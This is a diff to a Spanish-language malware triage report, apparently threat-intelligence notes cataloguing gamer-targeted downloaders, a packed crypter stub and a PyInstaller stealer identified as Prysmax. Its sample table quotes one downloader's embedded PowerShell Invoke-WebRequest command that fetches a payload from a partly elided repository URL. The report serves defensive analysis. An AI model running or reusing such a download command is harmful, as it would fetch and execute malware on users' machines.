@@ -14,7 +14,7 @@ Los **8 restantes** nunca habían sido triados. Todos pertenecen a la primera ol
 | `mims.exe` | 2024-12-30 | 2.202 KB | C nativo | **PACKED** — entropía 8.0 en todo el cuerpo, timestamp PE = 0 (antiforense), imports mínimos (kernel32 CreateProcessA + msvcrt). Crypter stub. Defender lo firma (bloqueo on-access en host). Requiere unpacking dinámico en VM. **Es el PRIMER artefacto del repo (día 0 de la cuenta)** |
 | `bazuken.exe` | 2025-01-03 | 270 KB | Rust | Downloader stub → embebe `powershell -Command "Invoke-WebRequest -Uri '…/wlt56/raw/main/zuwax.exe'`". Gemelo de baguvix (mismo tamaño) |
 | `baguvix.exe` | 2025-01-05 | 270 KB | Rust | Idéntico downloader → `zuwax.exe`. "baguvix" = cheat code de invencibilidad GTA San Andreas — coherente con victimología gamer |
-| `x3imvjlb.exe` | 2025-01-09 | 13.9 MB | PyInstaller | Payload Python empaquetado (linaje akuzativ/WCA). Entropía baja 0.18 (overlay PKG) |
+| `x3imvjlb.exe` | 2025-01-09 | 13.9 MB | PyInstaller | **Prysmax Python stealer completo** tras reversing pasivo de 4 transformaciones (ver `X3IMVJLB-LOADER-ANALYSIS-20261222.md`). Entropía baja 0.18 (overlay PKG) |
 | `Photos_2024.exe` | 2025-01-10 | 5.4 MB | Rust+reqwest | Downloader con nombre señuelo → `PAROHY.bat`. **Build user `XOSJOJKKSKS44`** — el mismo disposable user de la era WCA: el toolchain ya existía en enero 2025 |
 | `zzzzz.exe` | 2025-01-12 | 9.4 MB | PyInstaller | Otro payload Python empaquetado |
 | `buxs.exe` | 2025-01-14 | 5.4 MB | Rust | Downloader → `PAROHY1.bat`. Entropía 0.38 (padding masivo — probablemente icono/recursos inflados como FUD) |
@@ -35,7 +35,7 @@ Los **8 restantes** nunca habían sido triados. Todos pertenecen a la primera ol
 
 - `mims.exe`: unpacking dinámico en la VM (Defender lo firma en host — es el único
   de los 8 con detección activa, lo cual sugiere que el payload empaquetado es conocido)
-- `x3imvjlb.exe` / `zzzzz.exe`: extraer PKG PyInstaller (pyinstxtractor) y leer los .py
+- `zzzzz.exe`: completar revisión del PYZ restante (x3imvjlb ya quedó resuelto pasivamente como Prysmax Python)
 - `zuwax.exe`: mencionado en OSINT-ATTRIBUTION pero sin análisis propio (destino de los
   stubs bazuken/baguvix — sumar al pendiente)
 
